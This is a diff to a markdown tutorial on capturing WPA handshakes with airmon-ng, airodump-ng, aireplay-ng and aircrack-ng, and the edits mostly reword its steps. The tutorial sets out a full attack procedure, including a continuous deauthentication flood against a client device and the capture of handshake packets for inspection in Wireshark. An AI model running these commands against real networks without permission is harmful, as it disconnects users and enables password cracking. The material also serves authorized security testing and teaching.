@@ -15,34 +15,37 @@ iwconfig
 sudo airmon-ng start wlan0
 ```
 
-3. List available 2.5network  `--band bg` is for targetting 2.4GHz.
+3. List available 2.4 GHz networks. (`--band bg` for 2.4 GHz, `--band a` for 5 GHz)
 ```sh
 sudo airodump-ng wlan0mon --band bg
 ```
 
-4. Narrow the channel if you see one that shows more connections than others. Make sure `Data` has to have value, a lot more than 0, and the lower the `PWR` (e.g., pick -23, not -88) is, the better. In this example, we're pinning the channel `11`.
+4. Narrow the channel if you see one that shows more connections than others. Make sure `Data` has to have value; a lot more than 0. Look for `PWR`, the higher number the stronger signal (note: the values are negative in most systems).
+
+In this example, we're pinning the channel `11`.
 ```sh
 sudo airodump-ng -c 11 -w mytest -d {BSSID_OF_AP} wlan0mon
 ```
 
-Then if you see a STATION pops up, press the spacebar to pause the terminal output, grab the BSSID of AP and of client device.
+Then if you see a STATION pops up, press the spacebar to pause the terminal output, grab the BSSID of AP and of client device. Press spacebar again to undo the pause.
 
-We'll launch deauth against the client device:
+Now we're going to deauth the client device:
 ```sh
 sudo aireplay-ng --deauth 0 -a {BSSID_OF_AP} -c {BSSID_OF_CLIENT (STATION)} wlan0mon
 ```
-Run it a little while;
+Leave it a little while;
 
-Now check if you captured handshakes.
+Now verify if you captured handshakes.
 ```sh
 aircrack-ng mytest-01.cap
 ```
-If you successfully disconnected the target from the AP, you'll see something like below:
+
+If you successfully disconnected the target from the AP, the command prints something like this:
 ```
 Encryption
 WPA (1 handshake)
 ```
-Now open the file with wireshark then filter the list of packets with `eapol`. You should see some packets.
+Now open the cap file with wireshark. Filter the list of packets with `eapol`. You should see some packets.
 
 ```sh
 wireshark mytest-01.cap
